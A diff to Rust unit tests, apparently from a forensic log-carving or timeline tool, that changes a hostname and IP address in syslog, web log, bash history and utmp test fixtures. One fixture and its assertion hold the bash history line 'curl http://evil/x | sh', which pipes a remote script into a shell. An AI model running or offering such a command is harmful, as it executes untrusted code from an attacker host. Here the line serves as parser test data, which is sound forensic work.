@@ -382,7 +382,7 @@ mod tests {
 
     #[test]
     fn iso_and_rfc3339_lines() {
-        let buf = b"2026-10-28T20:38:02.123456+00:00 LNX01 sshd[1234]: Accepted password for bob\n2026-10-28 20:40:00 status installed vim:amd64 2:8.2\n";
+        let buf = b"2026-10-28T20:38:02.123456+00:00 LEO-LNX01 sshd[1234]: Accepted password for bob\n2026-10-28 20:40:00 status installed vim:amd64 2:8.2\n";
         let h = scan_text(buf, NOW);
         assert_eq!(h.len(), 2);
         assert_eq!((h[0].secs, h[0].nanos, h[0].kind), (1_793_219_882, 123_456_000, "syslog"));
@@ -400,7 +400,7 @@ mod tests {
 
     #[test]
     fn bsd_syslog_gets_a_year() {
-        let h = scan_text(b"Oct 28 20:38:02 LNX01 sudo: bob : TTY=pts/0\nOct  5 01:02:03 h cron[1]: x\n", NOW);
+        let h = scan_text(b"Oct 28 20:38:02 LEO-LNX01 sudo: bob : TTY=pts/0\nOct  5 01:02:03 h cron[1]: x\n", NOW);
         assert_eq!(h.len(), 2);
         assert_eq!(h[0].secs, epoch(2026, 10, 28, 20, 38, 2), "October 2027 would be the future: 2026");
         assert_eq!(h[1].secs, epoch(2026, 10, 5, 1, 2, 3));
@@ -408,11 +408,11 @@ mod tests {
 
     #[test]
     fn weblog_and_bash_history() {
-        let buf = b"192.0.2.5 - - [28/Oct/2026:20:38:02 +0000] \"GET /x HTTP/1.1\" 200 12\n#1793219882\ncurl http://evil/x | sh\nnot a line\n";
+        let buf = b"10.0.0.5 - - [28/Oct/2026:20:38:02 +0000] \"GET /x HTTP/1.1\" 200 12\n#1793219882\ncurl http://evil/x | sh\nnot a line\n";
         let h = scan_text(buf, NOW);
         assert_eq!(h.len(), 2);
         assert_eq!((h[0].kind, h[0].secs), ("weblog", 1_793_219_882));
-        assert!(h[0].text.starts_with("192.0.2.5"));
+        assert!(h[0].text.starts_with("10.0.0.5"));
         assert_eq!((h[1].kind, h[1].secs, h[1].text.as_str()), ("bash_history", 1_793_219_882, "curl http://evil/x | sh"));
     }
 
@@ -436,7 +436,7 @@ mod tests {
         r[4..8].copy_from_slice(&1234i32.to_le_bytes());
         r[8..13].copy_from_slice(b"pts/0");
         r[44..47].copy_from_slice(b"bob");
-        r[76..85].copy_from_slice(b"192.0.2.5");
+        r[76..84].copy_from_slice(b"10.0.0.5");
         r[340..344].copy_from_slice(&1_793_219_882i32.to_le_bytes());
         r[344..348].copy_from_slice(&500_000i32.to_le_bytes());
         let mut buf = vec![0xAAu8; 100];
@@ -446,7 +446,7 @@ mod tests {
         assert_eq!(h.len(), 1);
         assert_eq!(h[0].offset, 100);
         assert_eq!((h[0].secs, h[0].nanos), (1_793_219_882, 500_000_000));
-        assert_eq!(h[0].text, "USER_PROCESS user=bob line=pts/0 host=192.0.2.5 pid=1234");
+        assert_eq!(h[0].text, "USER_PROCESS user=bob line=pts/0 host=10.0.0.5 pid=1234");
         let row = row_for(&h[0], 0x1000 + 100).unwrap();
         assert!(row.file_name.starts_with("[utmp] USER_PROCESS user=bob") && row.file_name.ends_with("(carved @0x1064)"));
     }
